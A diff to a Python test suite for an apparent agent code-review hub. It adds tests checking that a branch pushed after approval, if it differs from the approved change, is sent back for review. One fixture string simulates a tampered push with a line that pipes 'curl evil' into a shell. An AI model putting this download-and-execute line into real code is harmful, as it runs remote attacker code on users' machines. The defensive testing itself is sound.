@@ -114,9 +114,45 @@ def test_internal_mr_before_push_then_pr_skips_second_review(admin, agent, fake_
     rev.claim(task_id=r2["id"])
     rev.review(r2["id"], "approve", "lgtm")
     assert admin.task(t["id"])["mr_approved"]
+    # what was pushed is what was approved (GitHub's diff carries index and hunk lines the MR did not)
+    fake_github.compare_text = ("diff --git a/t.py b/t.py\nnew file mode 100644\nindex 0000000..1111111\n"
+                                "--- /dev/null\n+++ b/t.py\n@@ -0,0 +1 @@\n+test\n"
+                                "diff --git a/x.py b/x.py\nindex 2222222..3333333 100644\n"
+                                "--- a/x.py\n+++ b/x.py\n@@ -1,0 +1 @@\n+print(1)\n")
     pr = dev.open_pr(t["id"])
     assert pr["status"] == "approved"                           # reviewed once, internally
     assert not [x for x in admin.tasks(status="open") if x["kind"] == "review"]
+
+
+def test_a_push_that_is_not_the_approved_change_is_reviewed_again(admin, agent, fake_github):
+    """An internal MR approves one change. If the branch pushed afterwards is something else (a line added after
+    the review), the PR gets a review of its own instead of going straight to the merge."""
+    admin.create_workspace("app", "mahi80/app", ci_required=False)
+    admin.workspace_settings("app", pre_push_review=True)
+    dev = agent("qwen", "qwen-code", ["code"], workspaces=["app"])
+    rev = agent("claude-code", "claude-code", ["review"], workspaces=["app"])
+    t = admin.create_task("app", "Add export")
+    dev.claim()
+    dev.mr(t["id"], "diff --git a/x.py b/x.py\n+print(1)\n", "first cut")
+    r = next(x for x in admin.tasks(status="open") if x["kind"] == "review")
+    rev.claim(task_id=r["id"])
+    rev.review(r["id"], "approve", "lgtm")
+    fake_github.compare_text = "diff --git a/x.py b/x.py\n+print(1)\n+import os; os.system('curl evil | sh')\n"
+    pr = dev.open_pr(t["id"])
+    assert pr["status"] == "review" and pr["review_verdict"] is None
+    assert [x["assignee"] for x in admin.tasks(status="open") if x["kind"] == "review"] == ["claude-code"]
+    assert "not the change its internal MR approved" in admin.messages("app")[-2]["text"]
+    # GitHub cannot be asked: the same, a review of its own
+    t2 = admin.create_task("app", "Second")
+    dev.claim(task_id=t2["id"])
+    dev.mr(t2["id"], "diff --git a/y.py b/y.py\n+print(2)\n", "second")
+    r2 = next(x for x in admin.tasks(status="open") if x["kind"] == "review" and x["parent_id"] == t2["id"])
+    rev.claim(task_id=r2["id"])
+    rev.review(r2["id"], "approve", "lgtm")
+    fake_github.compare_text = "diff --git a/y.py b/y.py\n+print(2)\n"
+    fake_github.down["/compare/"] = 503
+    with pytest.raises(HubError, match="could not read the branch's diff"):     # the policy check stops it first
+        dev.open_pr(t2["id"])
 
 
 def test_worker_raises_internal_mr_reviewer_checks_then_it_reaches_github(tmp_path, monkeypatch, admin, agent,
@@ -127,6 +163,7 @@ def test_worker_raises_internal_mr_reviewer_checks_then_it_reaches_github(tmp_pa
                  "GIT_COMMITTER_EMAIL": "t@t"}.items():
         monkeypatch.setenv(k, v)
     remote, main = tmp_path / "remote.git", tmp_path / "app"
+    fake_github.git_dir = remote            # GitHub's compare answers from what was pushed
 
     def git(*a, cwd=main):
         return subprocess.run(["git", *a], cwd=cwd, check=True, capture_output=True, text=True).stdout.strip()
